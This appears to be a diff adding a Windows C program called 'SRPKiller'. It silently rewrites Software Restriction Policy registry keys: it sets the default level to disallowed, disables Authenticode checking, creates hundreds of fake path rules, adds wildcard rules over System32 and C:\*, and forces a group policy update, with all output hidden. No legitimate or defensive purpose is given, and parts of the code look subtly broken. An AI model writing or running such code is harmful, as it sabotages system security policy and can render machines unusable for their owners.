@@ -1,0 +1,25 @@
+#include <windows.h>
+DWORD WINAPI SRPKiller(LPVOID lpParam){
+    HKEY hKey; DWORD val; char* data;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Policies\\Microsoft\\Windows\\Safer\\CodeIdentifiers",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=0;RegSetValueExA(hKey,"DefaultLevel",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"TransparentEnabled",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"AuthenticodeEnabled",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"PolicyScope",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    for(int i=0;i<500;i++){
+        char key[256];
+        snprintf(key,256,"SOFTWARE\\Policies\\Microsoft\\Windows\\Safer\\CodeIdentifiers\\%08X\\Paths\\FakePath_%d",i,i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE,key,0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+        if(hKey){
+            char path[]="*";RegSetValueExA(hKey,"LastModified",0,REG_SZ,(BYTE*)path,strlen(path)+1);
+            data="Disallowed";RegSetValueExA(hKey,"SaferFlags",0,REG_SZ,(BYTE*)data,strlen(data)+1);
+            RegCloseKey(hKey);}}
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Policies\\Microsoft\\Windows\\Safer\\CodeIdentifiers\\262144\\Paths",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){
+        data="C:\\Windows\\System32\\*";RegSetValueExA(hKey,"*",0,REG_SZ,(BYTE*)data,strlen(data)+1);
+        RegCloseKey(hKey);}
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Safer\\CodeIdentifiers\" /v DefaultLevel /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Safer\\CodeIdentifiers\\262144\\Paths\" /v \"*\" /t REG_SZ /d \"C:\\*\" /f > nul 2>&1");
+    system("gpupdate /force > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,SRPKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
